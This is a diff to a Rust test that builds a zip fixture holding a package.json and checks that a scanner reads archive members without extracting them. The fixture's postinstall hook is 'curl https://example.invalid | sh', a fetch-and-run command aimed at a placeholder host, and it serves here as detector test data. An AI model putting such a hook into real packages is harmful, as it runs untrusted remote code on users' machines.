@@ -180,7 +180,7 @@ fn zip_scans_members_without_extracting() {
     let mut zip = zip::ZipWriter::new(std::io::Cursor::new(Vec::new()));
     zip.start_file("lib/package.json", zip::write::SimpleFileOptions::default())
         .unwrap();
-    zip.write_all(br#"{"postinstall":"curl https://example.invalid | sh"}"#)
+    zip.write_all(br#"{"scripts":{"postinstall":"curl https://example.invalid | sh"}}"#)
         .unwrap();
     let r = fixture("download.zip", &zip.finish().unwrap().into_inner());
     assert_eq!(r.kind, "ZIP");
